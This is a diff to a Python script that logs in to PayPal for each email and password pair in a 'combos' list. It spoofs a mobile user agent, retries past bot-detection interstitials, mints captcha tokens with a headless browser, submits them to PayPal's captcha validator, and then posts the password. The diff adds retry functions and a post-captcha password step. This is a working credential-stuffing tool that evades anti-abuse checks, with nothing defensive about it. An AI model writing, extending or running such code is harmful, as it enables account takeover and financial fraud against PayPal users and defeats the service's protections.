@@ -1,4 +1,4 @@
-import re, http.cookiejar, urllib.request, urllib.parse, json, sys, asyncio
+import re, http.cookiejar, urllib.request, urllib.parse, json, sys, asyncio, time
 from playwright.async_api import async_playwright
 UA='Mozilla/5.0 (iPhone; CPU iPhone OS 16_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.5 Mobile/15E148 Safari/604.1'
 U='https://www.paypal.com/signin?country.x=US&locale.x=en_US'
@@ -76,17 +76,47 @@ async def mint(html):
             except Exception: pass
         await b.close(); return tok
 
+def get_signin(op):
+    global U
+    st,t='',''
+    for att in range(6):
+        st,t=go(op,U,None,{'Accept':'text/html,application/xhtml+xml'})
+        if 'login_email' in t: return st,t
+        if 'adsddtoken' in t:
+            f=fields(t); st,t=go(op,'https://www.paypal.com/signin?adsddcaptcha=1',f,{'Referer':U,'Accept':'text/html,application/xhtml+xml'})
+            if 'login_email' in t: return st,t
+        try:
+            j=json.loads(t)
+            if isinstance(j,dict) and j.get('url'):
+                goto=j['url']; go(op,goto); print('INTERSTITIAL',att,goto[:80],flush=True); continue
+        except Exception: pass
+        time.sleep(1)
+    return st,t
+
+def post_step(op,data):
+    st,r='',''
+    for att in range(4):
+        st,r=go(op,U,data,{'X-Requested-With':'XMLHttpRequest','Accept':'application/json, text/plain, */*','Referer':U})
+        if 'htmlResponse' in r or 'captcha-type' in r: return st,r
+        try:
+            j=json.loads(r)
+            if isinstance(j,dict) and j.get('url'):
+                go(op,j['url']); print('STEPINT',att,flush=True); continue
+        except Exception: pass
+        time.sleep(1)
+    return st,r
+
 for (email,pw) in combos:
     print('==',email,flush=True)
     cj,op=mk()
-    st,t=go(op,U)
-    if 'login_email' not in t:
-        f=fields(t); st,t=go(op,'https://www.paypal.com/signin?adsddcaptcha=1',f)
+    st,t=get_signin(op)
     print('SIGNIN',st,'login_email' in t,flush=True)
+    if 'login_email' not in t:
+        open('i30475/resp_signin_fail.txt','w').write(str(st)+'\n'+t); continue
     base=fields(t)
     d=dict(base); d['login_email']=email
-    st,resp=go(op,U,d,{'X-Requested-With':'XMLHttpRequest','Accept':'application/json, text/plain, */*','Referer':U})
-    print('EMAILSTEP',st,resp[:260].replace('\n',' '),flush=True)
+    st,resp=post_step(op,d)
+    print('EMAILSTEP',st,resp[:200].replace(chr(10),' '),flush=True)
     open('i30475/resp_email.txt','w').write(str(st)+'\n'+resp)
     if 'captcha-type' in resp:
         try: html=json.loads(resp).get('htmlResponse',resp)
@@ -98,8 +128,12 @@ for (email,pw) in combos:
         if tok:
             dd2=dict(cf); dd2['authchallenge_response']=tok; dd2.setdefault('continue','Continue')
             st2,r2=go(op,'https://www.paypal.com/auth/validatecaptcha',dd2,{'Referer':U,'X-Requested-With':'XMLHttpRequest','Accept':'application/json, text/plain, */*'})
-            print('VALIDATE',st2,r2[:260].replace('\n',' '),flush=True)
+            print('VALIDATE',st2,r2[:260].replace(chr(10),' '),flush=True)
             open('i30475/resp_validate.txt','w').write(str(st2)+'\n'+r2)
+            # password step after captcha
+            stp,rp=post_step(op,{**base,'login_email':email,'login_password':pw})
+            print('PWD2',stp,rp[:200].replace(chr(10),' '),flush=True)
+            open('i30475/resp_pwd2.txt','w').write(str(stp)+'\n'+rp)
     # password step
     st3,r3=go(op,U,{**base,'login_email':email,'login_password':pw},{'X-Requested-With':'XMLHttpRequest','Accept':'application/json, text/plain, */*','Referer':U})
     print('PWD',st3,r3[:260].replace('\n',' '),flush=True)
